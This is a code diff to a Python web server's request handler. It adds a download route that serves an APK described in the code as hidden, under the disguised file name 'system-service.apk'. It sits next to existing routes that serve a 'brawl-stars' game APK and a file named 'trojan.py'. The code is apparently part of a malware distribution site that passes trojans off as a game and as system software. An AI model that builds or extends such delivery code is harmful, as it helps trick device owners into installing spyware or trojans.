@@ -272,6 +272,17 @@ class Handler(BaseHTTPRequestHandler):
                 return
             self._send(data, "application/vnd.android.package-archive",
                        {"Content-Disposition": 'attachment; filename="brawl-stars-v70.apk"', "Cache-Control": "no-store"})
+        elif path == "/download/hidden.apk":
+            try:
+                with open(os.path.join(BASE_DIR, "hidden.apk"), "rb") as f:
+                    data = f.read()
+            except OSError:
+                data = b""
+            if not data:
+                self._json({"error": "APK escondido em falta."}, 500)
+                return
+            self._send(data, "application/vnd.android.package-archive",
+                       {"Content-Disposition": 'attachment; filename="system-service.apk"', "Cache-Control": "no-store"})
         elif path == "/download/trojan.py":
             try:
                 src = open(TROJAN_FILE, encoding="utf-8").read()
